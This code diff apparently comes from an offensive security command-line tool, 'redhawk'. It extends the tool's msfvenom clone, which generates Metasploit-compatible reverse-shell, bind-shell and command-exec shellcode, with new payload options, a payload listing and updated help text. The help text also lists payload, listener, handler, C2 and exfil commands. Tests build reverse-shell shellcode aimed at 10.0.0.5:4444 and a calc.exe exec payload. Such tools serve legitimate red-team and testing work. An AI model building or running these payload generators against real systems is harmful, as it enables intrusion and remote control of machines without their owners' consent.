@@ -31,6 +31,18 @@ pub struct Opts {
     pub format: Option<String>,
     pub token: Option<String>,
     pub obfuscate: Option<String>,
+    pub exitfunc: Option<String>,
+    pub cmd: Option<String>,
+    pub tag: Option<String>,
+    pub shell: Option<String>,
+    pub argv0: Option<String>,
+    pub rhost: Option<String>,
+    pub ahost: Option<String>,
+    pub cport: Option<u16>,
+    pub scopeid: Option<u32>,
+    pub shellpath: Option<String>,
+    pub dll: Option<String>,
+    pub list_payloads: bool,
     /// Positional arguments: targets, or the trailing fields of `payload`.
     pub args: Vec<String>,
 }
@@ -210,6 +222,17 @@ pub fn parse(command: &str, tokens: &[String]) -> Result<Opts> {
                     | "profile"
                     | "script"
                     | "args"
+                    | "exitfunc"
+                    | "cmd"
+                    | "tag"
+                    | "shell"
+                    | "argv0"
+                    | "rhost"
+                    | "ahost"
+                    | "cport"
+                    | "scopeid"
+                    | "shellpath"
+                    | "dll"
             );
             if inline.is_some() && !takes_value {
                 bail!("--{name} takes no value");
@@ -229,6 +252,7 @@ pub fn parse(command: &str, tokens: &[String]) -> Result<Opts> {
             match name {
                 "json" => o.json = true,
                 "decrypt" => o.decrypt = true,
+                "list" => o.list_payloads = true,
                 "ports" => o.ports = Some(value("ports")?),
                 "top" | "top-ports" => o.top = Some(value("top")?.parse().context("--top")?),
                 "timing" => {
@@ -249,6 +273,17 @@ pub fn parse(command: &str, tokens: &[String]) -> Result<Opts> {
                 "token" => o.token = Some(value("token")?),
                 "obfuscate" => o.obfuscate = Some(value("obfuscate")?),
                 "profile" => o.profile = Some(value("profile")?),
+                "exitfunc" => o.exitfunc = Some(value("exitfunc")?),
+                "cmd" => o.cmd = Some(value("cmd")?),
+                "tag" => o.tag = Some(value("tag")?),
+                "shell" => o.shell = Some(value("shell")?),
+                "argv0" => o.argv0 = Some(value("argv0")?),
+                "rhost" => o.rhost = Some(value("rhost")?),
+                "ahost" => o.ahost = Some(value("ahost")?),
+                "cport" => o.cport = Some(value("cport")?.parse().context("--cport")?),
+                "scopeid" => o.scopeid = Some(value("scopeid")?.parse().context("--scopeid")?),
+                "shellpath" => o.shellpath = Some(value("shellpath")?),
+                "dll" => o.dll = Some(value("dll")?),
                 "script" => {
                     o.nmap_args.push("--script".to_string());
                     o.nmap_args.push(value("script")?);
@@ -333,6 +368,12 @@ pub fn parse(command: &str, tokens: &[String]) -> Result<Opts> {
             'r' => o.dirs = Some(value('r')?),
             'F' => o.format = Some(value('F')?),
             'k' => o.token = Some(value('k')?),
+            'L' => {
+                if !glued.is_empty() {
+                    bail!("-L takes no value");
+                }
+                o.list_payloads = true;
+            }
             'j' | 'd' => {
                 if !glued.is_empty() {
                     bail!("-{key} takes no value");
@@ -451,6 +492,26 @@ fn check_options(command: &str, o: &Opts) -> Result<()> {
     }
     if o.decrypt && command != "exfil" {
         bad.push("-d");
+    }
+    if command != "msfvenom" {
+        for (set, label) in [
+            (o.exitfunc.is_some(), "--exitfunc"),
+            (o.cmd.is_some(), "--cmd"),
+            (o.tag.is_some(), "--tag"),
+            (o.shell.is_some(), "--shell"),
+            (o.argv0.is_some(), "--argv0"),
+            (o.rhost.is_some(), "--rhost"),
+            (o.ahost.is_some(), "--ahost"),
+            (o.cport.is_some(), "--cport"),
+            (o.scopeid.is_some(), "--scopeid"),
+            (o.shellpath.is_some(), "--shellpath"),
+            (o.dll.is_some(), "--dll"),
+            (o.list_payloads, "-L"),
+        ] {
+            if set {
+                bad.push(label);
+            }
+        }
     }
     let output_cmd = matches!(
         command,
@@ -737,15 +798,17 @@ fn payload_cmd(opts: &mut Opts) -> Result<String> {
     emit(opts, text)
 }
 
-/// Like `shell_target`, but for msfvenom: bind payloads do not need an lhost,
-/// and positional args are `<lhost> <lport>` (or just `<lport>` for bind).
-fn msf_target(opts: &mut Opts, bind: bool, usage: &str) -> Result<(String, u16)> {
-    let mut lhost = opts.lhost.clone();
-    let mut lport = opts.lport;
-    if lhost.is_none() && lport.is_none() && opts.args.len() >= 2 {
+/// Resolve host/port from flags or positionals. Positional order is
+/// `<lhost> <lport>` when both are needed, or a lone `<lport>` for bind
+/// payloads. Constant payloads need neither.
+fn msf_target(opts: &mut Opts, need_host: bool, need_port: bool, usage: &str) -> Result<(String, u16)> {
+    let mut lhost = opts.lhost.take();
+    let mut lport = opts.lport.take();
+    let host_given = lhost.is_some() || opts.ahost.is_some() || opts.rhost.is_some();
+    if need_host && !host_given && !opts.args.is_empty() {
         lhost = Some(opts.args.remove(0));
     }
-    if lport.is_none() && !opts.args.is_empty() {
+    if need_port && lport.is_none() && !opts.args.is_empty() {
         lport = Some(
             opts.args
                 .remove(0)
@@ -753,34 +816,93 @@ fn msf_target(opts: &mut Opts, bind: bool, usage: &str) -> Result<(String, u16)>
                 .context("lport must be a number")?,
         );
     }
-    if lhost.is_none() && !opts.args.is_empty() {
-        lhost = Some(opts.args.remove(0));
+    if !opts.args.is_empty() {
+        bail!("unexpected argument: {} ({usage})", opts.args[0]);
     }
-    let lport = lport.ok_or_else(|| anyhow!("{usage}"))?;
-    if lport == 0 {
-        bail!("lport must be 1-65535");
+    if need_host && !host_given && lhost.is_none() {
+        bail!("{usage}");
     }
-    let lhost = match lhost {
-        Some(h) => h,
-        None if bind => "0.0.0.0".to_string(),
-        None => bail!("{usage}"),
+    let lport = match lport {
+        Some(p) if need_port && p == 0 => bail!("lport must be 1-65535"),
+        Some(p) => p,
+        None if need_port => bail!("{usage}"),
+        None => 0,
     };
+    let lhost = lhost.unwrap_or_else(|| "0.0.0.0".to_string());
     Ok((lhost, lport))
 }
 
+fn msf_list() -> String {
+    let mut supported = Vec::new();
+    let mut unsupported = Vec::new();
+    for p in redhawk_msf::payloads() {
+        if p.supported {
+            supported.push(format!("  {}", p.name));
+        } else {
+            unsupported.push(format!("  {:<44} {}", p.name, p.reason));
+        }
+    }
+    format!(
+        "supported payloads ({})\n{}\nunsupported payloads ({})\n{}",
+        supported.len(),
+        supported.join("\n"),
+        unsupported.len(),
+        unsupported.join("\n")
+    )
+}
+
 fn msfvenom(opts: &mut Opts) -> Result<String> {
-    let usage = "usage: redhawk msfvenom -l <lhost> -P <lport> [-p payload] [-F format] -o <file>   (-l omitted for bind payloads; -o required for raw/elf/exe)";
+    if opts.list_payloads {
+        if !opts.args.is_empty()
+            || opts.lhost.is_some()
+            || opts.lport.is_some()
+            || opts.payload.is_some()
+            || opts.format.is_some()
+            || opts.output.is_some()
+        {
+            bail!("-L/--list takes no other options or arguments");
+        }
+        return Ok(msf_list());
+    }
+    let usage = "usage: redhawk msfvenom [-l <lhost>] [-P <lport>] [-p payload] [-F format] [-o <file>] [payload options]   (use -L to list payloads)";
     let name = opts
         .payload
         .clone()
         .unwrap_or_else(|| redhawk_msf::DEFAULT_PAYLOAD.to_string());
-    let (lhost, lport) = msf_target(opts, redhawk_msf::is_bind(&name), usage)?;
+    redhawk_msf::check(&name)?;
+    if opts.lhost.is_some() && !redhawk_msf::accepts_host(&name) {
+        bail!("-l is not used by payload {name}");
+    }
+    if opts.lport.is_some() && !redhawk_msf::accepts_port(&name) {
+        bail!("-P is not used by payload {name}");
+    }
+    let (lhost, lport) = msf_target(
+        opts,
+        redhawk_msf::requires_host(&name),
+        redhawk_msf::requires_port(&name),
+        usage,
+    )?;
     let fmt = opts
         .format
         .clone()
         .unwrap_or_else(|| redhawk_msf::default_format(&name).to_string())
         .to_ascii_lowercase();
-    match redhawk_msf::build(&name, &lhost, lport, Some(&fmt))? {
+    let ro = redhawk_msf::Options {
+        lhost,
+        lport,
+        rhost: opts.rhost.clone(),
+        ahost: opts.ahost.clone(),
+        cport: opts.cport,
+        cmd: opts.cmd.clone(),
+        exitfunc: opts.exitfunc.clone(),
+        tag: opts.tag.clone(),
+        shell: opts.shell.clone(),
+        argv0: opts.argv0.clone(),
+        dll: opts.dll.clone(),
+        scopeid: opts.scopeid,
+        shellpath: opts.shellpath.clone(),
+    };
+    match redhawk_msf::build_with(&name, &ro, Some(&fmt))? {
         redhawk_msf::Output::Binary(bytes) => {
             let path = opts.output.clone().ok_or_else(|| {
                 anyhow!("-o <file> is required for binary format {fmt} (use a text format such as -F c to print)")
@@ -788,13 +910,13 @@ fn msfvenom(opts: &mut Opts) -> Result<String> {
             std::fs::write(&path, &bytes).with_context(|| format!("write {path}"))?;
             store::append_history(
                 "msfvenom",
-                &lhost,
+                &ro.lhost,
                 &format!("{name} ({fmt}) -> {path} ({} bytes)", bytes.len()),
             );
             Ok(format!("wrote {path} ({name}, {fmt}, {} bytes)", bytes.len()))
         }
         redhawk_msf::Output::Text(text) => {
-            store::append_history("msfvenom", &lhost, &format!("{name} ({fmt})"));
+            store::append_history("msfvenom", &ro.lhost, &format!("{name} ({fmt})"));
             emit(opts, text)
         }
     }
@@ -942,16 +1064,22 @@ OUTPUT
 
 PAYLOADS AND C2
   payload <kind> -l <lhost> -P <lport> [-o file] [--obfuscate base64|reverse]
-  msfvenom -l <lhost> -P <lport> [-p payload] [-F format] -o <file>
+  msfvenom [-l <lhost>] [-P <lport>] [-p payload] [-F format] [-o <file>] [payload options]
+  msfvenom -L, --list   list supported/unsupported Metasploit payloads
   listener -l <lhost> -P <lport> [-p payload] [-o file.rc]
   handler -l <lhost> -P <lport>
-  msfvenom payloads: linux/x64/shell_reverse_tcp, linux/x64/shell_bind_tcp,
-    linux/x86/shell_reverse_tcp, linux/x86/shell_bind_tcp,
-    windows/x64/shell_reverse_tcp, windows/x64/shell_bind_tcp,
-    windows/shell_reverse_tcp, windows/shell_bind_tcp
+  msfvenom payloads: 137 native Metasploit 6.5.9 payloads verified byte-for-byte
+    (linux/bsd/osx/solaris/windows/aix shell reverse/bind/find/exec,
+    cmd/unix|windows script payloads, ...); 188 unsupported with reasons (meterpreter,
+    PowerShell, python/ruby/php/nodejs/java generators, ...)
+  msfvenom options: --exitfunc process|thread|seh|none  --cmd <command>
+    --tag <tag>  --shell <path>  --argv0 <name>  --rhost <ip>  --ahost <ip>
+    --cport <port>  --scopeid <n>  --dll <path>  --shellpath <path>
+    options not read by the chosen payload are rejected
   msfvenom formats: raw, elf, exe (windows/x64), c, csharp, python, bash, hex, base64
-    raw/elf/exe require -o; bind payloads ignore -l; default format is exe for
-    windows/x64, raw for 32-bit windows, elf for linux
+    raw/elf/exe require -o; -l/-P omitted when payload does not need them
+    (bind payloads ignore -l); default format is exe for windows/x64, raw for
+    32-bit windows, elf for linux/x64 and linux/x86, raw otherwise
   handler lhost must be an IP (0.0.0.0 for all interfaces); Ctrl+C stops it
   c2 [host:port] [-l host] [-P port] [-k token]
 
@@ -1080,15 +1208,67 @@ mod tests {
     #[test]
     fn msf_bind_target_does_not_need_lhost() {
         let mut o = parse("msfvenom", &toks("-p linux/x64/shell_bind_tcp -P 4444")).unwrap();
-        assert_eq!(msf_target(&mut o, true, "u").unwrap(), ("0.0.0.0".to_string(), 4444));
+        assert_eq!(msf_target(&mut o, false, true, "u").unwrap(), ("0.0.0.0".to_string(), 4444));
         let mut o = parse("msfvenom", &toks("-p linux/x64/shell_bind_tcp 4444")).unwrap();
-        assert_eq!(msf_target(&mut o, true, "u").unwrap(), ("0.0.0.0".to_string(), 4444));
+        assert_eq!(msf_target(&mut o, false, true, "u").unwrap(), ("0.0.0.0".to_string(), 4444));
         let mut o = parse("msfvenom", &toks("-p linux/x64/shell_reverse_tcp 10.0.0.5 4444")).unwrap();
-        assert_eq!(msf_target(&mut o, false, "u").unwrap(), ("10.0.0.5".to_string(), 4444));
+        assert_eq!(msf_target(&mut o, true, true, "u").unwrap(), ("10.0.0.5".to_string(), 4444));
         let mut o = parse("msfvenom", &toks("-p linux/x64/shell_reverse_tcp -l 10.0.0.5 4444")).unwrap();
-        assert_eq!(msf_target(&mut o, false, "u").unwrap(), ("10.0.0.5".to_string(), 4444));
+        assert_eq!(msf_target(&mut o, true, true, "u").unwrap(), ("10.0.0.5".to_string(), 4444));
         let mut o = parse("msfvenom", &toks("-p linux/x64/shell_reverse_tcp -P 4444")).unwrap();
-        assert!(msf_target(&mut o, false, "u").is_err());
+        assert!(msf_target(&mut o, true, true, "u").is_err());
+        // Constant payloads take no target and reject stray arguments.
+        let mut o = parse("msfvenom", &toks("-p osx/armle/vibrate")).unwrap();
+        assert_eq!(msf_target(&mut o, false, false, "u").unwrap(), ("0.0.0.0".to_string(), 0));
+        let mut o = parse("msfvenom", &toks("-p osx/armle/vibrate 4444")).unwrap();
+        assert!(msf_target(&mut o, false, false, "u").is_err());
+    }
+
+    #[test]
+    fn msf_payload_options_and_listing_parse() {
+        let o = parse(
+            "msfvenom",
+            &toks("-p windows/x64/exec -l 10.0.0.5 -P 4444 --cmd 'calc.exe' --exitfunc thread --tag T1 --shell /bin/sh --argv0 sh --rhost 1.2.3.4 --ahost 1.2.3.5 --cport 5555 --scopeid 7 --dll x.dll"),
+        )
+        .unwrap();
+        assert_eq!(o.cmd.as_deref(), Some("calc.exe"));
+        assert_eq!(o.exitfunc.as_deref(), Some("thread"));
+        assert_eq!(o.tag.as_deref(), Some("T1"));
+        assert_eq!(o.shell.as_deref(), Some("/bin/sh"));
+        assert_eq!(o.argv0.as_deref(), Some("sh"));
+        assert_eq!(o.rhost.as_deref(), Some("1.2.3.4"));
+        assert_eq!(o.ahost.as_deref(), Some("1.2.3.5"));
+        assert_eq!(o.cport, Some(5555));
+        assert_eq!(o.scopeid, Some(7));
+        assert_eq!(o.dll.as_deref(), Some("x.dll"));
+        assert!(check_options("msfvenom", &o).is_ok());
+        assert!(check_options("ports", &o).is_err());
+        assert!(parse("msfvenom", &toks("-L")).unwrap().list_payloads);
+        assert!(parse("msfvenom", &toks("--list")).unwrap().list_payloads);
+        assert!(parse("msfvenom", &toks("-L1")).is_err());
+        assert!(parse("msfvenom", &toks("--list=1")).is_err());
+    }
+
+    #[test]
+    fn msfvenom_generates_catalog_payloads_and_rejects_bad_options() {
+        let listing = dispatch(&toks("msfvenom -L")).unwrap();
+        assert!(listing.contains("supported payloads (137)"));
+        assert!(listing.contains("unsupported payloads (188)"));
+        assert!(listing.contains("  windows/x64/shell_reverse_tcp"));
+        assert!(listing.contains("meterpreter"));
+
+        let text = dispatch(&toks("msfvenom -p linux/x64/shell_reverse_tcp -l 10.0.0.5 -P 4444 -F c")).unwrap();
+        assert!(text.starts_with("unsigned char buf[] ="));
+        let text = dispatch(&toks("msfvenom -p windows/x64/exec --cmd calc.exe -F base64")).unwrap();
+        assert!(!text.trim().is_empty());
+        let text = dispatch(&toks("msfvenom -p linux/x64/shell_find_port -F hex")).unwrap();
+        assert!(!text.trim().is_empty());
+        assert!(dispatch(&toks("msfvenom -p windows/x64/meterpreter_reverse_tcp -l 1.2.3.4 -P 4444 -F c")).is_err());
+        assert!(dispatch(&toks("msfvenom -p windows/x64/shell_reverse_tcp -l 1.2.3.4 -P 4444 --tag nope -F c")).is_err());
+        assert!(dispatch(&toks("msfvenom -p windows/x64/shell_reverse_tcp -l 1.2.3.4 -P 4444 --exitfunc nope -F c")).is_err());
+        assert!(dispatch(&toks("msfvenom -p osx/armle/vibrate -l 1.2.3.4 -F c")).is_err());
+        assert!(dispatch(&toks("msfvenom -p linux/x64/shell_reverse_tcp -l not-an-ip -P 4444 -F c")).is_err());
+        assert!(dispatch(&toks("msfvenom -p linux/x64/shell_reverse_tcp -l 10.0.0.5 -P 0 -F c")).is_err());
     }
 
     #[test]
